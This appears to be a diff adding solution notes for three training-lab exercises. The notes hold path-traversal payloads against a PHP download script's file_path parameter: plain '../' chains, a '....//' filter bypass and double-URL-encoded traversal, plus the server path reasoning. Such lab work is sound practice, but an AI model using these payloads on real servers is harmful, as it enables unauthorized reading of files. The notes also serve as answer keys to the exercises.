@@ -1,0 +1,13 @@
+https://lab.eqst.co.kr:8086/exam26/down/download2.php?file_path=/lib/file/faq/../../../../../../../../../../../../../../../../answer1/down.txt
+
+-download2.php
+/lib/file/faq/test.jpg
+/var/www/html/lib/file/faq/test.jpg
+/var/www/html/exam26/down/ + file_path
+/var/www/html/exam26/down/lib/file/faq/test.jpg
+/answer1/down.txt
+
+https://lab.eqst.co.kr:8087/exam27/down/download2.php?file_path=/lib/file/faq/....//....//....//....//....//....//....//....//....//....//....//....//....//....//answer2/down.txt
+
+https://lab.eqst.co.kr:8088/exam28/down/download2.php?file_path=/lib/file/faq/%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66answer3/down.txt
+
